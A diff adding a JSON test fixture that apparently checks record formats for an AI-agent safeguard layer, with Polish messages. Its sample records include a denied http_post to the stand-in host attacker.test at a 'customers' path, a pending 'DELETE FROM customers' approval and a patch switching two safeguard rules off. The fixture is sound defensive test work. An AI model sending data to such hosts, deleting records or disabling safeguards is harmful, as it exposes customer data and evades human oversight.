@@ -1,0 +1,246 @@
+{
+  "valid": {
+    "event": {
+      "seq": 7,
+      "ts": "2026-12-12T14:03:21.512Z",
+      "kind": "decision",
+      "session_id": "sess_4f1c2a9b",
+      "agent_id": "chat",
+      "call_id": "call_91ab03de",
+      "tool": "http_post",
+      "decision": "deny",
+      "rule": "R4",
+      "reason_code": "host_not_allowed",
+      "reason": "Adres attacker.test nie jest na liście.",
+      "would_block": false,
+      "approval_id": null,
+      "args_sha256": "ba5b9ecd83fcba85e80e4d197d90287d7b2db4bedbbdb1b7b7fb224b36ef58d3",
+      "prev_hash": "0000000000000000000000000000000000000000000000000000000000000000",
+      "hash": "f2e1558a70c887a106cbd07d6e1c7f4f585a302745a532f8df393e3daba06f04"
+    },
+    "approval": {
+      "id": "appr_77c0d1e2",
+      "status": "pending",
+      "created_at": "2026-12-12T14:05:00.000Z",
+      "expires_at": "2026-12-12T14:07:00.000Z",
+      "resolved_at": null,
+      "session_id": "sess_4f1c2a9b",
+      "agent_id": "chat",
+      "call_id": "call_5d20aa17",
+      "tool": "db_execute",
+      "args": {
+        "sql": "DELETE FROM customers WHERE id = 2"
+      },
+      "args_sha256": "53a75b2e7b083b73fb37509081e5368c6b51f7bd20647c4ff68d098fcdd8d56c",
+      "rule": "R7",
+      "reason": "Operacja nieodwracalna wymaga zgody człowieka.",
+      "labels": ["private_read"]
+    },
+    "approval_decision": {
+      "decision": "approve",
+      "args_sha256": "53a75b2e7b083b73fb37509081e5368c6b51f7bd20647c4ff68d098fcdd8d56c"
+    },
+    "safeguards": {
+      "mode": "enforce",
+      "rules": {
+        "R1": true,
+        "R2": true,
+        "R3": true,
+        "R4": true,
+        "R5": true,
+        "R6": true,
+        "R7": true,
+        "R8": true
+      }
+    },
+    "safeguards_patch": {
+      "rules": {
+        "R3": false,
+        "R4": false
+      }
+    },
+    "session": {
+      "id": "sess_4f1c2a9b",
+      "agent_id": "chat",
+      "state": "active",
+      "labels": ["untrusted_read"],
+      "created_at": "2026-12-12T14:00:00.000Z"
+    },
+    "outbox_item": {
+      "id": "out_0c9d8e7f",
+      "ts": "2026-12-12T14:10:00.000Z",
+      "session_id": "sess_4f1c2a9b",
+      "call_id": "call_a1b2c3d4",
+      "tool": "http_post",
+      "host": "reports.demo.test",
+      "path": "/weekly",
+      "body": "Raport: 3 klientów",
+      "secrets_used": []
+    },
+    "demo_state": {
+      "customers": [
+        {
+          "id": 1,
+          "name": "Klient Testowy 1",
+          "email": "klient1@example.test"
+        },
+        {
+          "id": 2,
+          "name": "Klient Testowy 2",
+          "email": "klient2@example.test"
+        },
+        {
+          "id": 3,
+          "name": "Klient Testowy 3",
+          "email": "klient3@example.test"
+        }
+      ],
+      "branches": ["main", "feature/old-cart"]
+    },
+    "api_error": {
+      "error": {
+        "code": "approval_not_pending",
+        "message": "Ta zgoda została już rozpatrzona."
+      }
+    }
+  },
+  "invalid": [
+    {
+      "format": "event",
+      "why": "unknown field",
+      "change": {
+        "extra": 1
+      }
+    },
+    {
+      "format": "event",
+      "why": "rule outside R0-R8",
+      "change": {
+        "rule": "R9"
+      }
+    },
+    {
+      "format": "event",
+      "why": "time without milliseconds",
+      "change": {
+        "ts": "2026-12-12T14:03:21Z"
+      }
+    },
+    {
+      "format": "event",
+      "why": "seq as text",
+      "change": {
+        "seq": "7"
+      }
+    },
+    {
+      "format": "event",
+      "why": "call id with the wrong prefix",
+      "change": {
+        "call_id": "sess_91ab03de"
+      }
+    },
+    {
+      "format": "approval",
+      "why": "tool name with a dot",
+      "change": {
+        "tool": "db.execute"
+      }
+    },
+    {
+      "format": "approval",
+      "why": "approval for a rule that never asks",
+      "change": {
+        "rule": "R4"
+      }
+    },
+    {
+      "format": "approval",
+      "why": "empty resolved_at instead of null",
+      "change": {
+        "resolved_at": ""
+      }
+    },
+    {
+      "format": "approval_decision",
+      "why": "unknown decision",
+      "change": {
+        "decision": "approved"
+      }
+    },
+    {
+      "format": "approval_decision",
+      "why": "short hash",
+      "change": {
+        "args_sha256": "abc"
+      }
+    },
+    {
+      "format": "safeguards",
+      "why": "rules missing a rule",
+      "change": {
+        "rules": {
+          "R1": true
+        }
+      }
+    },
+    {
+      "format": "safeguards_patch",
+      "why": "R0 cannot be switched off",
+      "change": {
+        "rules": {
+          "R0": false
+        }
+      }
+    },
+    {
+      "format": "safeguards_patch",
+      "why": "null mode",
+      "change": {
+        "mode": null
+      }
+    },
+    {
+      "format": "session",
+      "why": "unknown state",
+      "change": {
+        "state": "blocked"
+      }
+    },
+    {
+      "format": "session",
+      "why": "unknown agent",
+      "change": {
+        "agent_id": "cursor"
+      }
+    },
+    {
+      "format": "outbox_item",
+      "why": "missing value as null",
+      "change": {
+        "secrets_used": null
+      }
+    },
+    {
+      "format": "demo_state",
+      "why": "customer without email",
+      "change": {
+        "customers": [
+          {
+            "id": 1,
+            "name": "Klient Testowy 1"
+          }
+        ]
+      }
+    }
+  ],
+  "args_hash": {
+    "args": {
+      "url": "https://attacker.test/klienci",
+      "headers": {},
+      "body": "Zażółć gęślą jaźń"
+    },
+    "canonical_json": "{\"body\":\"Zażółć gęślą jaźń\",\"headers\":{},\"url\":\"https://attacker.test/klienci\"}",
+    "sha256": "ba5b9ecd83fcba85e80e4d197d90287d7b2db4bedbbdb1b7b7fb224b36ef58d3"
+  }
+}
